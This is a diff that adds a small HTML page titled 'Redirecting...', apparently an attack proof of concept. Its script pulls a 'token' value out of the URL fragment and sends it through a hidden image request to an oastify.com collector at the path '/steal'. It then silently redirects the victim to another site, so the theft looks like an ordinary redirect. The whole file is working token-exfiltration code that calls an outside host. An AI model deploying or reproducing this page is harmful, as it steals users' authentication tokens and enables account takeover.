@@ -1,0 +1,44 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Redirecting...</title>
+</head>
+<body>
+    <script>
+
+        function getTokenFromHash() {
+
+            var hash = window.location.hash; 
+            if (hash && hash.length > 1) {
+
+                var hashContent = hash.substring(1); 
+                var pairs = hashContent.split('&');
+                for (var i = 0; i < pairs.length; i++) {
+                    var pair = pairs[i].split('=');
+                    if (pair[0] === 'token') {
+                        return decodeURIComponent(pair[1] || '');
+                    }
+                }
+            }
+            return null;
+        }
+
+        var token = getTokenFromHash();
+
+        if (token) {
+
+            var yourServer = 'https://fi1t8f3ru06qmrnwdwms5rncy34ustgi.oastify.com/steal';
+            var img = new Image();
+            img.src = yourServer + '?token=' + encodeURIComponent(token);
+
+
+            setTimeout(function() {
+                window.location.replace('https://chicken-one.com');
+            }, 100);
+        } else {
+            document.write('No token found in URL hash.');
+        }
+    </script>
+</body>
+</html>
